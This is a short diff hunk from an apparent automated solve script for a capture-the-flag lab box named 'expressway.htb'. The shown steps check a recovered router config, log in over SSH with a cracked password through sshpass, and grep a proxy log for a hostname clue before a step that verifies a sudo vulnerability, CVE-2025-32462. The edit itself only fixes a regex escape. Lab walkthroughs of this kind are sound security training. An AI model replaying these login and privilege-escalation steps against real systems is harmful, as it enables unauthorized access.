@@ -32,7 +32,7 @@ grep -Fq 'crypto isakmp policy 1' ciscortr.cfg
 grep -Fq 'hostname expressway' ciscortr.cfg
 
 echo "[5/7] Discover the host alias from the inactive Squid access log"
-HOSTNAME_CLUE="$(sshpass -p "$CRACKED" ssh "${SSH_OPTS[@]}" "ike@$TARGET" "grep -o 'offramp\\.expressway\\.htb' /var/log/squid/access.log.1 | head -n 1" 2>/dev/null)"
+HOSTNAME_CLUE="$(sshpass -p "$CRACKED" ssh "${SSH_OPTS[@]}" "ike@$TARGET" "grep -o 'offramp\.expressway\.htb' /var/log/squid/access.log.1 | head -n 1" 2>/dev/null)"
 test "$HOSTNAME_CLUE" = "offramp.expressway.htb"
 
 echo "[6/7] Verify CVE-2025-32462 with both vulnerable sudo binaries"
